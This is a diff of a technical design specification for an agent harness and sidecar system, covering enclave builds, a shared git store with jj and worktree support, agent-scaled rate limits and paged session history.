+ `ur-enclave`: Debian 13, built reproducibly with mkosi from pinned package snapshots; signed releases, versioned with `ur`. It holds `ur` (enclave build), the system git, a pinned jj (§52.3), OpenSSH's client tools, build-essential, Python 3, Node.js LTS, Go, Rust (rustup), the usual network and debugging tools, nothing listening, no login on any console (serial, virtual or vsock), and an init with only §11.7’s launch inputs for its provider. Its expected measurements are computed offline for each provider's firmware and VM layout (`sev-snp-measure`, TDX measurement tools, or dstack-mr), published with the release in DESIGN §4.10's two-person signed `SHA256SUMS`, and pinned in the policy (§5.4) as `reproduced`; logging them to Sigstore's Rekor waits for the release log, which is Later (DESIGN §2.19). AWS's enclave image is built on Ubuntu 24.04 LTS by the same recipe, since AWS lists no Debian for SEV-SNP (11.3). On a provider that offers EPC-1's second form, the same contents travel as a signed payload the provider's measured init checks against `HOST_DATA` or `MRCONFIGID`.
 
 **Shapes.** Prices are the provider's times the 1.20 markup (§9.6), set in the catalog at each gate:
 
@@ -5242,7 +5253,7 @@ CO-5: "Sidecar should have a built in minimal version of ssh that allows remotel
 | Forwarding | Refuse local, remote, agent and X11 forwarding. Container listeners retain their own mapping and approval path (§26.6) |
 | Global requests | where §12.6 requires session binding, `evidence@ur.io` with a nonce, which the server answers itself, outside the agents' container, with fresh evidence binding this session (12.6) |
 | Users | `agent` and `root`. Defer `edit` (§12.9). a session runs as the user the rule allowed (12.5) |
-| Limits | 16 sessions a client, 64 an enclave; idle sessions closed after 12 hours |
+| Limits | 16 sessions a client, 64 an enclave; a daemon's calls to one enclave as one user share a session's connection, once `ssh_exec` is built (§53.6); idle sessions closed after 12 hours |
 
 ### 12.5 Who may log in
 
@@ -5372,6 +5383,7 @@ CO-8: "a minimal version of git for the harness to use with our EVS." This secti
 | R-GIT-2 | Reads and writes EVS git-mode repos, keeping EVS's rules: the committer rule ([owner decision 81](DESIGN.md#od-81)), the tip CAS ([owner decision 141](DESIGN.md#od-141)), SHA-1 only ([owner decision 249](DESIGN.md#od-249)) | DESIGN §11.11 |
 | R-GIT-3 | Covers what coding agents use | derived; [Rpt:bb] |
 | R-GIT-4 | Small: no cgo, fits the sdk's size budgets | DESIGN §18.10 |
+| R-GIT-5 | A repo's history is on a device once, packed, whatever number of worktrees use it (§52.2) | CO-181 |
 
 ### 13.3 What exists
 
@@ -5391,13 +5403,14 @@ CO-8: "a minimal version of git for the harness to use with our EVS." This secti
 ```text
 workspace   a worktree in the agent's workspace (§7.5) with git's own on-disk layout: .git/HEAD, refs, loose
             objects, index version 2; stock git can open a full clone on a desktop for debugging, never a sparse
-            or lazily fetched one, whose unfetched paths and objects it would read as deleted or missing; packs
-            appear only in transfer
+            or lazily fetched one, whose unfetched paths and objects it would read as deleted or missing; history
+            is read from the device's packed store, which the worktree borrows (§52.2)
 remote      exactly one kind: ur://<net>/<repo> (DESIGN §11.11's names); no http, ssh or file remotes, so the local
             Harness reaches nothing but EVS
 clone       reads the ref's head through the evs client (DESIGN §11.9), fetches the commit and tree records it needs,
             and fetches blobs only for the paths checked out: --sparse <prefix> limits a checkout to a prefix, and a
-            blob outside it is fetched when a command first reads it, as a promisor remote is
+            blob outside it is fetched when a command first reads it, as a promisor remote is; a blob the store
+            holds is not fetched again, and every push's provenance is judged all the same (§52.2)
 fetch/pull  the same, from the last pin; pull is fetch then merge
 commit      builds objects with the strict codecs; committer per owner decision 81 (<client_id>@ur.invalid, the
             agent's name as committer name)
@@ -5433,7 +5446,7 @@ scan        for §36's scanner alone, never an agent's tool: a read-only scan of
 | `status` | short and long forms, `--porcelain` (v1), `-s`, `-b` |
 | `diff` | worktree, `--staged`/`--cached`, `<rev>`, `<rev>..<rev>`, paths; `--stat`, `--name-only`, `--name-status`, `-U<n>`; Myers diff, git's unified format |
 | `add`, `rm`, `mv` | paths, `-A` (within the worktree), `-u` |
-| `commit` | `-m` (repeatable), `-a`, `--amend` (unpushed commits only), `--allow-empty` |
+| `commit` | `-m` (repeatable), `-a`, `--amend` (unpushed commits only), keeping the commit's extra headers, such as jj's change id, except signatures and a legacy encoding (D-JJ-6), `--allow-empty` |
 | `log` | `-n`, `--oneline`, `--stat`, `--format` with `%H %h %s %an %ad %cr`, `<rev>`, `-- <path>` |
 | `show` | a commit, `<rev>:<path>` |
 | `branch`, `switch`, `checkout`, `restore` | create, list, delete; `switch -c`; `checkout <branch>`, `checkout -- <path>`; `restore [--staged] <path>` |
@@ -5442,8 +5455,9 @@ scan        for §36's scanner alone, never an agent's tool: a read-only scan of
 | `stash` | `push`, `pop`, `list`, `drop` |
 | `fetch`, `pull`, `push` | to and from `ur://` only |
 | `tag` | lightweight and annotated |
+| `worktree` | `add [-b <branch>] [--detach] <path> [<commit-ish>]`, `list [--porcelain]`, `remove [--force]`, in stock git's own layout; a linked worktree shares its repository's store and its untrusted mark (Q-JJ-7) |
 | `grep` | fixed strings and RE2 regular expressions, `-n`, `-i`, `-l`, paths |
-| Not supported | `rebase`, `cherry-pick`, `revert`, `bisect`, `blame`, `submodule`, `worktree`, `lfs`, hooks, filters, `config` beyond `user.*` reads; each answers "not supported by ur git; supported: …" so the agent changes approach instead of retrying |
+| Not supported | `rebase`, `cherry-pick`, `revert`, `bisect`, `blame`, `submodule`, `lfs`, hooks, filters, `config` beyond `user.*` reads; each answers "not supported by ur git; supported: …" so the agent changes approach instead of retrying |
 
 ### 13.6 The agent's tool
 
@@ -5486,6 +5500,9 @@ No hooks, attributes-driven filters, smudge or clean drivers, config includes or
 |---|---|---|---|
 | Merge bugs corrupt an agent's work | medium | lost edits | conformance against stock git (§18); merges never push by themselves |
 | Agents expect commands it lacks | high | wasted turns | the explicit answers of 13.5; telemetry of unsupported commands, counted (no arguments), to choose additions |
+| A prune of the device's store drops an object a borrowing worktree needs | medium | a broken worktree | registered roots; nothing pruned that isn't proved unreached (§52.2) |
+| The shared store hides a taint | medium | untrusted text acts as trusted | provenance judged per worktree, never by presence (D-JJ-2, §52.2) |
+| Our packs are wrong | low | lost history | each pack read back before a loose object goes; EVS holds the pushed history (§52.2) |
 
 ### 13.13 Phasing
 
@@ -5760,6 +5777,7 @@ By inference, this is about one person's full time from M12 and one and a half f
 | `ur enclave attach <name>`, `ur enclave ssh <name> [cmd]` | §7.10, §12 |
 | `ur ssh <host> [cmd]` | §12.8. The editor, agent and config helpers in §12.9 are deferred |
 | `ur git …` | §13 |
+| `ur jj setup [<dir>] [--network=<net>] [--agent=<name>] [--json]`, `ur mount add <dir> --repo=<id> --jj` | §52.3: a stock jj clone of an EVS repo given this sidecar's identity and refs, and a new clone made with jj beside git. `ur jj` answers no other command |
 | `ur rg …` | §32: ripgrep's arguments and output over `ur://` paths and local files, the index narrowing what it reads; from a harness's process it taints each run its process ancestry binds before printing untrusted lines |
 | `ur harness instructions [show\|edit]`, `ur harness --plan "<prompt>"` | §33.7, §33.11: the person's instructions, edited in $EDITOR on /dev/tty; a prompt that stops after its plan, for Go |
 | `ur harness deadline [<time>\|+<duration>\|none]`, `ur harness --deadline <time\|duration> "<prompt>"` | §35.5: shows the current run's deadline, or sets, extends or removes it, "No deadline"; the person's own act, read from /dev/tty with no harness process among its ancestors (DESIGN §5.8), never a run's |
@@ -6644,6 +6662,9 @@ Compute adds the following checks.
 | Linux updates (CO-105) | INTEGRATION.md's UPD-1 to UPD-13, in Linux containers: a script install updated by one preview, one yes and one rename, harness entries and units untouched; both signatures or nothing; the floor, a replayed statement and an expired one; the self-test, a cut-off update and `--rollback`; `.deb`, `.rpm` and `.pkg.tar.zst` through their managers, no package file written by `ur`; a snap, Homebrew, a cloud VM, macOS and Windows named; key statements; the daily check, its words and turning it off; a check that names no one; a wrong clock named and every download stopped at its size; and no agent, no root and `--yes` only with `sudo -n` |
 | Google AI plans (CO-108) | INTEGRATION.md's GPLAN-1 to GPLAN-10, against a fake Antigravity speaking ACP and a fake Google sign-in page, and before each release a live test account: connecting on a computer, and from a phone in the enclave by the sign-in relay; runs from every device, their prompts sent to the asker; no Google login read or held, no model turn and no gateway; only the person's own devices; the limits' shares and the ask at a spent limit; a Team's policy and where calls leave; a scheduled program; the disclosure first; and each pinned release's conformance run, the least version and the read-only fallback |
 | Frontier labs (CO-112) | INTEGRATION.md's FL-1 to FL-10, with recorded harnesses, fixture homes and a fake of each lab's settings page: TEE only and a Team's floor and provider list refusing runs sent to attached sessions, on the asking device and in the session's daemon, a queued run among them; MCP's results given under the floor only to a session on the gateway; an agent's message to support asking under it; `ur install`'s line, with one name and in the checklist's preview; each lab's training line, the conformance run's reading of the labs' pages, and a changed default asking again with grace 0; and Where your words go's rows on the site |
+| jj and the device's git store (CO-180, CO-181) | INTEGRATION.md's JJ-1 to JJ-12: many worktrees of one repo adding little beyond one packed history, on every path `ur git` has; a shared store that hides no taint; a prune that never breaks a borrower; an executed drop reaching every pack; packs written with no system git read by stock git; and stock jj's clone, push, amend and fetch at each supported release, its unnamed work listed by the scan |
+| Many agents (CO-182, CO-183) | INTEGRATION.md's MANY-2 and MANY-4 to MANY-11, and MANY-14: a power cut at every step of the shared log; one download for many readers with each one's trust its own; a push of one's own always seen; bursts that wait and refusals that cost nothing; one token refresh; and costs counted, not timed, for writes, `status` and checkouts. MANY-1, MANY-3 and MANY-12 are on branches not yet joined, and MANY-13, 200 agents for 10 minutes, isn't written |
+| Long sessions (CO-184) | INTEGRATION.md's LONG-1 to LONG-4: a slow view losing no text, each piece of text costing its own size, a thread read a page at a time from this device or EVS, and erased text leaving every copy |
 | Where TEE work runs (CO-113) | INTEGRATION.md's TEE-1 to TEE-14: one instance per run, the faster of two drawn, and at most about 2 in N runs on any instance; the holder in every label, and the custody evidence that names a custodian; runs with the `private` mark on custodians by default, and every enclave offer naming its holder and what it could read; Any verified seller at the cheapest equivalent seller, its prices checked against the seller's own; Cheapest by, never past its deadline; §5.3's CPU and GPU floors; the places sidecar never pays for; streams shaped in sidecar's enclaves; and no surface saying it doesn't matter who or where |
 
 ### 18.1 The harness bench
@@ -6838,6 +6859,8 @@ After M10's exit, on the same `sidecar` branches (DESIGN §23.4), with the same 
 **Where TEE work runs** (CO-113). In the second pass, after entry 20's fold, all of it, as the owner decided (CO-116, Q-TEE-16), in three steps: first §5.3's CPU and GPU checks and one instance per run, on M12b's TEE path; then the holder in every label, custody evidence, what may run where, residency, the places never paid for and the disclosures' new versions, on M12b, M14 and M15; then Any verified seller with its price checks, the catalog's new fields, Cheapest by on M13a's schedules, the create sheet's order and streams shaped in sidecar's enclaves. Until then M12b's TEE path runs §5.3's checks as the current design has them (Appendix I). The asks to TEE sellers go out after launch (Q-TEE-5).
 
 **TEE inference at launch** (CO-82, CO-84). Not in the second pass: before the merge, with the current build (DESIGN-SECOND-PASS.md, entry 10). M12b builds the TEE path for every TEE provider, its E2E clients, GPU evidence through NRAS and beacon nonces, from M12a's broker; Partner P’s adapter only if the deferral ends and Partner P commits in writing, and Chutes' with the path; Chutes' payment in gamma, on §10's jobs; and the direct payment, Partner P's in US dollars, with Chutes' USDC fallback (§10.10). Partner P's models reach people after G-PROV-partner-p, Chutes' after G-PROV-chutes, and launch holds until one of them passes (CO-83); the external audit of §5 and §6.6 follows the merge (K-111). M12b's exit adds INTEGRATION.md's TEEP-1 to TEEP-11 passing.
+
+**The third pass** (CO-180 to CO-184). Built on the sidecar branches on 2026-12-22 and 2026-12-23, after the second pass, none of it waiting on another company: the shared git store and stock jj (§52), then the log, the queues, joined reads, waiting limits and 200 agents (§53), beside the work on long sessions (§7.6, §24.5). 52.10 and 53.12 say what waits. D-JJ-4 holds `ur jj` until the bench.
 
 **Linux updates** (CO-105, CO-107). Not in the second pass, as the owner decided: before the merge, with DESIGN's M6, where Q-REPO-6 placed its answer (DESIGN-SECOND-PASS.md, entry 17). The owner decided Q-REPO-6 against its recommended answer, so M6 builds `ur update`, the daily check, the release layout and the stable path once, to the owner's answer; `ur doctor`'s Updates check and the uninstall script's part come with §38 in the second pass. M6's exit adds INTEGRATION.md's UPD-1 to UPD-11 and UPD-13 passing.
 
@@ -7717,7 +7740,7 @@ message ComputeSearchAuthorization {   // sealed back under sealed_payee's HPKE 
 | Before sending | the objective and each query are checked against the record's redaction patterns (DESIGN §16.7), its secret rules and its personal-data rules (email addresses, phone numbers) both, a value the person kept as not secret passing (§37.7); in a run the person is attached to, a personal-data match first becomes a `confirm` request showing the query and what matched, the call parked meanwhile (§34.6), and the search leaves if the person confirms, since a person may mean to look up an address of their own; otherwise a match refuses the search and tells the model why, since a query leaves in plaintext (D-SRCH-4); in a tainted run, until G-SRCH-parallel settles whether the gateway fetches a URL it is given (21.5), so does an objective or query that names a URL or host the run may not fetch (§22.5) |
 | Shaping | the body holds `objective` (left out when empty), `search_queries` and `mode`, and nothing else (21.5); sources and recency go into the objective's words, as Parallel advises, since the gateway documents no filter |
 | Locale | none sent: the gateway takes none, and nothing ties a query to a place beyond its own words and the exit's address |
-| Limits | 50 searches a run and 30 a minute per agent by default, set per agent; the budgets and the network's daily cap bound the rest (21.9) |
+| Limits | 50 searches a run for up to 8 agents, growing with them (§53.7), and 30 a minute per agent by default, set per agent; the budgets and the network's daily cap bound the rest (21.9) |
 | To the model | between the untrusted-data markers, from a whitelist of fields: `[n] title — url (publish_date)` and the result's excerpts, each result's excerpts cut at 3,000 characters and the whole at 20,000; `warnings` as one line; never `search_id`, `session_id` or `usage` |
 | To the UI | `details` with `kind: "web_search"` and `keep: false`: the objective, the queries and mode, each result's title, URL, site, date and first excerpt, the charge, and the disclosure's one-line summary, "Parallel reads this search and may train on it; URnetwork does not see it", linking to its full text (CO-33); the apps render a results list with links, the terminal a numbered list (§7.11). Apps hold `keep: false` details in memory only and after a reload show the call and "results not kept". No image is loaded (§7.6) |
 | Recorded | a stub (CO-26): the tool entry keeps the call (objective, queries, mode), the number of results, the SHA-256 of the gateway's answer, the payment's nonce and transaction, and the charge, and its result text reads `[web_search: n results; not kept]`. The run's record of what the agent did stays complete; Parallel's output is what it leaves out. A resumed run sees the stub; the agent's own messages, which cite what it used, are kept as any are; CO-25 leaves this a stub in ingested transcripts too (§24.9) |
@@ -8026,7 +8049,7 @@ Other media types: `text/plain` and `text/markdown` become `text`; JSON becomes 
 | Parsing | sidecar's own extractor on `golang.org/x/net/html` and its charset decoder, modules sidecar already requires; nothing runs, nothing more is loaded; a parse failure returns the raw text, truncated |
 | `robots.txt` | read once per site per day, and a fetch refused where it disallows `ur-fetch` by name; rules for `*` do not bind it, since it fetches one page when a person's agent asks, as a browser does, not as a crawler (Q-FETCH-3) |
 | Cache | none across runs; within a run, a URL fetched in the last 5 minutes is answered from memory, so reading on with `start` does not fetch again |
-| Rates | 60 fetches a run and 20 a minute per agent by default, set per agent; 5 a second per device, since no server sees a fetch to count it per network |
+| Rates | 60 fetches a run for up to 8 agents, growing with them (§53.7), and 20 a minute per agent by default, set per agent; 5 a second per device, a fetch past it waiting its turn first (§53.6), since no server sees a fetch to count it per network |
 
 **Amended by the owner 2026-11-29 (QD-1467, a question the build raised).** Where does a device learn an exit's own addresses, which §22.4's check refuses under `exits` and without which `exits` is refused? *Answer:* The exit answers its own addresses on the link. When a window opens a bridge link to an exit, the exit's sidecar answers its interface addresses and the public address it is reached by, in a small RPC on DESIGN §6's subprotocol, which travels only device to device over a Required link; the egress checks against that answer for the life of the session, and §22.4's Address checks row names it as the check's source. Until it lands, `exits` stays refused (`egress_exit_unknown`). Why: no statement goes stale, the exit is the one party that knows its addresses, and the check keeps a fetch through a network's own exit from reaching that host's own services by its public or LAN address. DESIGN.md's §6.11 writes the RPC, `EXIT_ADDRESSES` 0x1903 and `EXIT_ADDRESSES_RESULT` 0x1904 with exit_addresses.proto's two messages, into its fences since the eighteenth fold (track dr26-fold), protocol/design_unfenced_test.go's lines for them leaving.
 
@@ -8174,7 +8197,7 @@ For both local and served search, a sign-in code or secret part of its link must
 | Seen | reads set no flag: mail the person has not looked at stays unread. The summary card offers "Mark these read" for the messages the summary cites, which the app performs as the person's own act, writing `seen` to `f/` as its mail view does (`ur harness` asks on the terminal), never through an agent's tool; a message the run read but the summary did not cite stays unread, listed on the card as "not in the summary"; no agent tool marks, files or deletes mail at launch (Q-MAILCAL-4) |
 | Codes and links | The mail component recognizes one-time codes using the finder behind `GetOneTimeCodes` (DESIGN §15.9) and checks for sign-in, reset, verification and magic links. Until the person selects `allow` for `sign_in_mail`, the tool withholds these codes and links from every model, including local models, in reads and search results. Keep the sender, subject and time. Apply the same rule to MCP and enclave sessions. Do not match secrets in search or keep a list of withheld values in logs. The tool filters its own result before recording the hash. The run renderer has no withholding mode. The skill names a code without copying it to a summary, event or message. The person can still see codes in the apps (QD-1631, QD-1658) |
 | Attachments | listed, never opened, but for an invitation's `text/calendar` part (Q-MAILCAL-14), which `mail_read` returns parsed on the device by 23.7's iCalendar parser, under its caps, as each event's method, title, start, end, zone, all-day, location, recurrence in words, organizer and number of attendees, never the part's bytes, between the untrusted-data markers; an agent that wants any other attachment asks the person to open it (Later) |
-| Rates | 200 mail reads a run in the Harness; MCP keeps DESIGN §16.4's per-session rates |
+| Rates | 200 mail reads a run in the Harness for up to 8 agents, growing with them (§53.7); MCP keeps DESIGN §16.4's per-session rates |
 | On Community | the mailbox is in the network's current store ([owner decision 816](DESIGN.md#od-816)): with a store indexer, the network store, which every device's agents read, a device away from the holder reading from its cache; with none, the island of the network's one mail receiver device (DESIGN §15.4), so agents there, on that device and the sidecars it admitted, read mail, as do the agents of a device paired with the receiver, through the pairing while the receiver is online, that device keeping only the bounded cache its other reads keep (DESIGN §15.4's D-MAIL-19; [owner decision 816](DESIGN.md#od-816)'s answer 25); an agent elsewhere finds no mailbox and says so, naming the receiver |
 
 ### 23.5 Where the mail goes
@@ -8638,9 +8661,10 @@ message CallContext {                       // ModelCallBody field 15 (§6.8)
 - **Large parts.** An item whose recorded form passes 16 KiB, too large to ride in its push's payload (DESIGN §11.7), keeps its large parts (a result's text, an image, `details`, a fetched page) as `session_blob` entries of at most 8 MiB, the record's largest body (RECORD.md section 5.2), referenced by SHA-256 and entry id. A part of up to 64 MiB is kept whole, in at most eight pieces; a larger one by its hash and size, with the run's coverage gap `oversize`. A run stays under DESIGN §16.7's 256 MiB a run-hour, a setting, past which parts go by hash and size with the same gap.
 - **No server-side deduplication.** Bytes are never shared across runs, members or networks: that would take convergent encryption, which shows the server which items are equal, or content-defined chunking, whose chunk sizes leak (DESIGN §11.7). Deduplication happens on the device, within one run, over plaintext the device already holds.
 - **Versioning.** Nodes and blobs are record stream files, created once and never replaced, so a versioning setting does not apply to them; a redaction replaces one only as an erasure does, a `redacted` entry standing in its place (§37.9).
-- **Headers in the chain, bodies apart.** A session entry (kinds 54 and 55) is one record entry filed as two files of its writer's stream: at `e/<n>`, where every entry sits (RECORD.md section 5.2), its `RecordEntry` with the signed header, `sealed_body` empty and `body_apart` (field 6) set; and at `s/<n>`, the same n, its sealed body alone, opened with the key row its `e/` file names. Every reader reads every `e/` file, so it verifies each writer's chain seq by seq with nothing taken on trust: an approval filed after any number of session entries, and the session entries up to the writer's head, verify on a device that has fetched no session body. A reader fetches a body when it opens, continues, forks or exports the run (24.7), the vault's mirror every body, and holds it to its header's `body_commitment`: a match completes the entry, and a mismatch alarms and shows the body invalid, as for any body (RECORD.md section 5.5's step 5). Until then the body reads `deferred` while its file is in the stream; `withheld` while its writer still holds it (24.10); and `dropped` once a `coverage` entry the writer files for its run at the drop names its seq in `bodies_dropped`, or once the writer is revoked or removed, its spool gone with it. None of the three alarms or moves a chain; a missing header is still a gap and a second header at one seq a fork, alarmed as RECORD.md section 5.5 has them, and a file at `s/<n>` with no header at `e/<n>` in its push or an earlier one is ignored and alarmed. An ingester files a deposited session entry the same way in its own stream (RECORD.md section 5.4). Every reader learns `s/` and `body_apart` at format 1, before `record.proto` freezes at M3 (RECORD.md section 5.7; Appendix D), so a reader released before M11 still verifies a vault's chains whole and shows session entries generically, their bodies deferred, and the layout needs no activation point (Q-CTXH-17).
+- **Headers in the chain, bodies apart.** A session entry (kinds 54 and 55) is one record entry filed as two files of its writer's stream: at `e/<n>`, where every entry sits (RECORD.md section 5.2), its `RecordEntry` with the signed header, `sealed_body` empty and `body_apart` (field 6) set; and at `s/<n>`, the same n, its sealed body alone, opened with the key row its `e/` file names. Every reader reads every `e/` file, so it verifies each writer's chain seq by seq with nothing taken on trust: an approval filed after any number of session entries, and the session entries up to the writer's head, verify on a device that has fetched no session body. A reader fetches a body when it opens, continues, forks or exports the run (24.7), or shows a page of it (24.6), the vault's mirror every body, and holds it to its header's `body_commitment`: a match completes the entry, and a mismatch alarms and shows the body invalid, as for any body (RECORD.md section 5.5's step 5). Until then the body reads `deferred` while its file is in the stream; `withheld` while its writer still holds it (24.10); and `dropped` once a `coverage` entry the writer files for its run at the drop names its seq in `bodies_dropped`, or once the writer is revoked or removed, its spool gone with it. None of the three alarms or moves a chain; a missing header is still a gap and a second header at one seq a fork, alarmed as RECORD.md section 5.5 has them, and a file at `s/<n>` with no header at `e/<n>` in its push or an earlier one is ignored and alarmed. An ingester files a deposited session entry the same way in its own stream (RECORD.md section 5.4). Every reader learns `s/` and `body_apart` at format 1, before `record.proto` freezes at M3 (RECORD.md section 5.7; Appendix D), so a reader released before M11 still verifies a vault's chains whole and shows session entries generically, their bodies deferred, and the layout needs no activation point (Q-CTXH-17).
 - **The vault, not the agent repo.** The history is the record, so it lives where §7.7 put it: the author's vault, owner-bound, under the record's chains, erasure, retention and disclosure (Q-CTXH-1). The agent repo (§20.4) is readable by the member's other agents and holds an agent's inbox and notes, never history.
 - **Journal first.** The Harness and the gateway journal each node, sealed and signed, before the call that reads it is sent, and each node of the response before the event that completes it goes out (`response.output_item.done`, `content_block_stop`, the chunk carrying `finish_reason`), so before any tool it asks for can start, since a harness may start a tool as its item completes (Codex takes function calls from `response.output_item.done`, §8.3), and before the stream's terminal event (IC-19); the record's journal (RECORD.md section 5.3), local and fsynced, is all IC-19 waits for. A call whose context cannot be journaled is not made.
+- **This device's copy** (CO-184). The bodies of the runs a device wrote or has shown are also kept, sealed, under its session component (`copy/`), at most 512 MiB in all (`LocalCopyByteCount`), the runs used longest ago going whole. A run's thread opens and pages back from it with no request. It is a cache of the vault and never a source: each entry was signed here or verified as it was fetched, an erased or expired entry leaves it with the sync that says so, and losing it costs one fetch.
 - **Pushes.** Session entries make no push of their own at a call: they leave in the push that carries their call's `model_call` entry (§6.8), which each call made before CO-25, or at the turn's end, or 60 s after the oldest of them was journaled (`record.session_push_secs`, 30-300), whichever comes first, so recording a call's context adds bytes to a member's pushes, not pushes (24.10); a device lost before then loses that minute, a `downtime` gap. A writer's stream lands in seq order (RECORD.md section 5.5), so any earlier push it makes, an approval request's among them, carries the session headers journaled before its own entries and may leave their bodies to a later push: a header never waits behind a later entry, and only a body ever waits (24.10).
 - **Enclaves.** An agents' enclave is one of its sponsor's devices (CO-43, §11.4), so it writes its session entries into the vault as a desktop does, in its calls' pushes (above), and reads every run of the member's there (24.7); its history counts toward its sponsor's share (24.10). A lost incarnation loses only what it had not pushed, a `downtime` gap of its run, which on Community includes what it queued while its store's holder was away (§11.9). The network's indexer enclave runs no Harness and writes none.
 - **The rest of the record is unchanged.** A Harness run also writes RECORD.md's `context` entries (stage 1 at its start, stage 2 at each model change, with the prompts its run card reads), `tool_call` entries with empty `input` and `output` and, in the header's `content`, a `ContentRef` to the result's node (Appendix D), and `model_call`, `coverage` and `cost` entries, so run cards, search, team projections and cost read it as they read any run. Coverage gains the sources `harness` and `gateway` and the gap `context_partial` (24.8).
@@ -8672,6 +8696,8 @@ inexact    where exact is false the rebuild is the recorded form: each redaction
            part sits where the original was, and the counts say how many; pruned parts and erased nodes are
            marked as they are found (24.10)
 ```
+
+**A page at a time** (CO-184). A screen reads a run's session in pages, newest first, from the run's end or from a node, so a thread of any length opens at once and scrolls back to its first message. A node's place comes from the headers the device already holds, and its text from memory, this device's own copy (24.5), then EVS. Each node is checked as a whole read checks it: its body against its header, its item against its hash, its chain against its parent's. A large part stays out of the page and is read by range. An erased or expired node keeps its place, with no text. A rebuild, a continuation and an export still read the run whole.
 
 A member's device rebuilds any call of a run it reads: `ur harness show <run> --call <n>`, which prints a rebuilt context only to a terminal and otherwise stubs, first tainting each run its process ancestry binds (DESIGN §16.10's cli rule); the apps' run view; and `ur harness export`, which writes Pi's v3 JSONL with every node and part and counts as `ur record export --run <id> --bodies`, so RECORD.md section 9's who, confirm and record rows bind it: confirmed on /dev/tty or in an app, a harness ancestor's run tainted first, and a `disclosure` entry written before the first line. An agent reads another run's nodes through `record_query`, which returns a raw kind's body only when the entry is named (RECORD.md section 5.6); a flagged or untrusted node (24.7) returns as an untrusted stub unless `untrusted: include`, which taints the reader first (RECORD.md section 5.5).
 
@@ -9214,7 +9240,7 @@ Connection v1, JSON, the one file (connection.json, versionless) of a secret rep
 | Hosts | a token goes only to the definition's token and userinfo endpoints and to API hosts that both the record and the current definition list, `https` on 443; no redirect is followed with a token: an API's `3xx` answers `redirected`, naming the target's host alone, since pre-signed URLs carry credentials in their paths and queries |
 | Request | `Authorization: Bearer`, set by the daemon; `User-Agent: ur-connect/<version>`; `Accept`; `Content-Type: application/json` with a body; no cookies kept; no header from the agent |
 | Caps | 1 MiB a request body, 32 KiB in a tainted run, whose approval card shows it whole; 4 MiB a response; 20 seconds a call |
-| Rates | 30 calls a minute per agent, 5 a second per device, 300 a run; in a tainted run, 50 reads a run |
+| Rates | 30 calls a minute per agent, 5 a second per device, a call past it waiting its turn first (§53.6), 300 a run for up to 8 agents, growing with them (§53.7); in a tainted run, 50 reads a run, however many its agents |
 | Cost | no compute charge: the bytes are transfer, as all traffic is ([owner decision 10](DESIGN.md#od-10)) and a calendar call's are (§23.7) |
 
 **Amended by the owner 2026-11-29 (QD-1466, a question the build raised).** Which task builds the `direct` route for connections and calendar links, which CONN-M13-02's `ServiceEgressDialer` expects from FETCH-M13-01's egress but FETCH-M13-01 does not build? *Answer:* CONN builds the direct route for connections and calendar links in its own file: a dialer from the device's own stack, its names resolved by DoH from the device to the remote resolvers, never the OS resolver, every answer held to `EgressAddressCheck`, its dials pinned with `net.Dialer`. It is composed beside `SidecarEgress` in the Sidecar's `ServiceEgressDialer`, and absent on js, where ur.io has no own-stack dial; `SidecarEgress` keeps §22.4's rule that the egress never leaves directly. Why: §22.4 and IC-7 describe the egress as the one way out through the network, and every other caller relies on that; direct is the connection's own exception, owned where §25.8 places it. DESIGN.md carries nothing it changes.
@@ -12915,10 +12941,11 @@ direct    a child's questions, approvals, disclosures and connection requests go
           with agent_send and agent_inbox (§20.7) without the parent relaying, within §20.7's wakes
 limits    4 levels deep, as now, since depth guards against recursion; no fixed width: §7.9's 8 concurrent
           agents go, and the hosts' capacity (§35.15), the run's budget, which children draw on (§7.9), and
-          the providers' limits bound how many run at once; a backstop guards against runaway launches, 32
-          agents at work a run, or half the logical cores across its hosts if that is more: a launch past it
-          waits through the wait helper, cause agent, shown queued in the agent tree like any other wait, and
-          starts as one ends, first-pass work first (§35.13), never refused (Q-PAR-9)
+          the providers' limits bound how many run at once; a backstop guards against runaway launches, 200
+          agents at work a run on a desktop (Q-MANY-8), and on a phone or in an enclave 32, or half the logical
+          cores across its hosts if that is more: a launch past it waits through the wait helper, cause agent,
+          shown queued in the agent tree like any other wait, and starts as one ends, first-pass work first
+          (§35.13), never refused (Q-PAR-9); an agent waiting for a person holds no place (§53.3)
 spread    children's calls spread over each model's instances, and the alternates the person named, as any
           calls do (34.9); a parent may give its children different models
 off       for a parent whose model the bench turned pushed answers off for (34.12), children's answers come
@@ -12930,8 +12957,9 @@ off       for a parent whose model the bench turned pushed answers off for (34.1
 ```text
 own       a child launched with a write tool, to work in a git repository its parent has cloned, works in a copy
           of the parent's worktree in its own workspace (§7.5), on its own branch, ur/<parent>/<child>, from
-          the parent's HEAD with its unpushed commits, so nothing is pushed to start it; ur git has no worktree
-          command (§13.5), so the Harness makes the copy, sparse where the parent's clone is, within the
+          the parent's HEAD with its unpushed commits, so nothing is pushed to start it; the Harness makes the
+          worktree on the device's shared store, with a copy of the parent's unpushed objects, its files copied
+          by copy-on-write where the file system can (§52.2), sparse where the parent's clone is, within the
           child's own workspace cap; in an enclave, the system git's worktree in the agents' container
 back      when the child ends, the Harness pushes its branch to the repo in EVS, under the child's run's
           provenance, and the child's answer names it; the parent fetches and merges it (§13.5's three-way
@@ -13179,7 +13207,7 @@ The Harness keeps its own tools bundled, `rg`, `git` and `ssh` (§12, §13, §32
 
 **D-PAR-5 (proposed).** A call still running at its foreground limit, 30 s unless the bench sets another, becomes a job that goes on while the agent does, its end arriving as a message between turns; `background: true` starts any call as one; `job_read`, `job_wait` and `job_stop`; 8 jobs at once per agent, or the logical cores of its hosts if that is more, as a backstop behind the hosts' capacity (§35.15), the rest queued and shown (34.6). *Why:* Q-PAR-5, Q-PAR-6; R-PAR-1; TomasuLLM.
 
-**D-PAR-6 (proposed).** A child's final answer reaches its parent as a message when it ends; `agent_wait(agents, any|all, timeout?)` stays for a parent with nothing else to do; a launch carries what the child needs, and children whose paths touch the same files or modules are told of each other; a writer child in a git repository works on its own branch in a copy of its parent's worktree, which the parent merges and the Harness checks merged; a child's questions and approvals go to the person directly; depth stays at 4, §7.9's 8 concurrent agents go, and a backstop of 32 agents at work a run, or half the logical cores across its hosts if that is more, makes a launch past it wait, cause `agent`, never refused (34.8, §35.15). *Why:* Q-PAR-4; R-PAR-2 to R-PAR-4; Kimi K2.5, Anthropic's research system; Passes Alone, Fails Together.
